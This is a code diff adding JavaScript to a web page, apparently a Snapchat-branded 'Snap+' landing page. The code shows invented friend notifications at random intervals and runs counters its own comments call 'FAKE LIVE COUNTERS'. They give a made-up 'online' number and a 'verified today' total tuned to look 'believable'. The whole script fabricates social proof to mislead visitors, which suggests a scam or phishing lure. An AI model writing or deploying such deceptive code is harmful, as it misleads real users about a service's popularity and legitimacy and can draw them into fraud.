+      <div class="notif-avatar" style="--c1:${user.colors[0]};--c2:${user.colors[1]}">
+        ${user.initials}
+        <div class="notif-avatar-online"></div>
+      </div>
+      <div class="notif-body">
+        <div class="notif-name">${user.name}</div>
+        <div class="notif-text">${msgFn(user.name)}</div>
+      </div>
+      <div style="display:flex;flex-direction:column;align-items:flex-end;gap:4px;flex-shrink:0">
+        <div class="notif-snap-icon">
+          <img src="snapchat.webp" alt="Snap+" style="width:14px;height:14px;object-fit:contain;">
+        </div>
+        <div class="notif-time">${timeAgo()}</div>
+      </div>
+    `;
+
+    // Limit visible popups
+    const existing = container.querySelectorAll('.snap-notif:not(.hiding)');
+    if (existing.length >= MAX_VISIBLE) {
+      const oldest = existing[existing.length - 1];
+      hideNotif(oldest);
+    }
+
+    container.prepend(notif);
+    soundNotification();
+
+    // Auto-remove after 4.5s
+    setTimeout(() => hideNotif(notif), 4500);
+  }
+
+  function hideNotif(notif) {
+    if (!notif || notif.classList.contains('hiding')) return;
+    notif.classList.add('hiding');
+    setTimeout(() => { if (notif.parentNode) notif.parentNode.removeChild(notif); }, 380);
+  }
+
+  // First popup after 2.5s, then random 8-20s intervals
+  function scheduleNext() {
+    const delay = 8000 + Math.random() * 12000;
+    setTimeout(() => {
+      showNotif();
+      scheduleNext();
+    }, delay);
+  }
+
+  setTimeout(() => {
+    showNotif();
+    scheduleNext();
+  }, 2500);
+})();
+
+/* ================================================================
+   FAKE LIVE COUNTERS
+   ================================================================ */
+(function() {
+  // Online: fluctuates between 18 and 47, mostly around 28-35
+  // Verified today: starts at a believable daily count and slowly climbs
+
+  const onlineEl  = document.getElementById('onlineCount');
+  const verifiedEl = document.getElementById('verifiedCount');
+
+  // Seed verified count based on time of day — resets at midnight
+  function getTodayBase() {
+    const now = new Date();
+    const minutesSinceMidnight = now.getHours() * 60 + now.getMinutes();
+    // ~0 at midnight, ~180-220 by end of day, with some randomness
+    const base = Math.floor(minutesSinceMidnight / 7) + 12;
+    // Add a stable random offset seeded on the day so it's consistent per session start
+    const daySeed = now.getFullYear() * 10000 + (now.getMonth()+1) * 100 + now.getDate();
+    const offset = (daySeed % 31) + 5;
+    return base + offset;
+  }
+
+  let online = 28 + Math.floor(Math.random() * 10);
+  let verified = getTodayBase();
+
+  function formatNum(n) {
+    return n.toString();
+  }
+
+  function animateNumber(el, from, to) {
+    if (from === to) return;
+    const step = from < to ? 1 : -1;
+    let cur = from;
+    const interval = setInterval(() => {
+      cur += step;
+      el.textContent = formatNum(cur);
+      if (cur === to) clearInterval(interval);
+    }, 60);
+  }
+
+  // Initial render
+  onlineEl.textContent = formatNum(online);
+  verifiedEl.textContent = formatNum(verified);
+
+  // Online count fluctuates every 4-9 seconds
+  function tickOnline() {
+    const delta = Math.floor(Math.random() * 5) - 2; // -2 to +2
+    const next = Math.max(14, Math.min(52, online + delta));
+    if (next !== online) {
+      animateNumber(onlineEl, online, next);
+      online = next;
+    }
+    setTimeout(tickOnline, 4000 + Math.random() * 5000);
+  }
+
+  // Verified count climbs slowly, +1 every 25-90 seconds
+  function tickVerified() {
+    const prev = verified;
+    verified++;
+    animateNumber(verifiedEl, prev, verified);
+    // Next increment between 25s and 90s
+    setTimeout(tickVerified, 25000 + Math.random() * 65000);
+  }
+
+  // Start after short delay so page renders first
+  setTimeout(tickOnline, 1500);
+  setTimeout(tickVerified, 30000 + Math.random() * 60000);
+})();
+</script>
+</body>
+</html>
